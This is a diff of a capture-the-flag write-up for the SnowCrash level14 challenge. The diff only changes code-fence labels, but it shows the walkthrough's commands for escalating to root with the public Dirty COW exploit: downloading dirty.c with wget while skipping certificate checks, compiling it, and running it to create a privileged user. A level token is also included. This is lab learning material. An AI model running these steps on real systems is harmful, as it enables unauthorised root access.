@@ -1,6 +1,6 @@
 # Abstract
 
-```shell
+```console
 level14@SnowCrash:~$ cd /tmp
 level14@SnowCrash:/tmp$ wget --no-check-certificate https://raw.githubusercontent.com/firefart/dirtycow/master/dirty.c
 [...]
@@ -20,12 +20,12 @@ Check flag.Here is your token : 7QiHafiNa3HVozsaXkawuYrTstxbpABHD8CPnHJ
 
 ## Initial indications
 
-```shell
+```console
 level14@SnowCrash:~$ ls -l
 total 0
 ```
 
-```shell
+```console
 level14@SnowCrash:~$ find / -user flag14 -print 2>/dev/null
 level14@SnowCrash:~$
 ```
@@ -34,7 +34,7 @@ level14@SnowCrash:~$
 
 We can get additional system information with `uname -a`. 
 
-```shell
+```console
 level14@SnowCrash:~$ uname -a
 Linux SnowCrash 3.2.0-89-generic-pae #127-Ubuntu SMP Tue Jul 28 09:52:21 UTC 2015 i686 athlon i386 GNU/Linux
 ```
@@ -47,7 +47,7 @@ The dirty cow vulnerability is a local privilege escalation bug that exploits a 
 
 First we need to get a program, that is going to create a new user with root privileges for us. [[3]](https://github.com/firefart/dirtycow)
 
-```shell
+```console
 level14@SnowCrash:~$ cd /tmp
 level14@SnowCrash:/tmp$ wget --no-check-certificate https://raw.githubusercontent.com/firefart/dirtycow/master/dirty.c
 --2023-01-02 11:52:55--  https://raw.githubusercontent.com/firefart/dirtycow/master/dirty.c
@@ -67,13 +67,13 @@ Saving to: `dirty.c'
 
 Then we need to compile our program. 
 
-```shell
+```console
 level14@SnowCrash:/tmp$ gcc -pthread dirty.c -o dirty -lcrypt
 ```
 
 We run it with the password we want our new user to have as a parameter.
 
-```shell
+```console
 ./dirty password
 ```
 
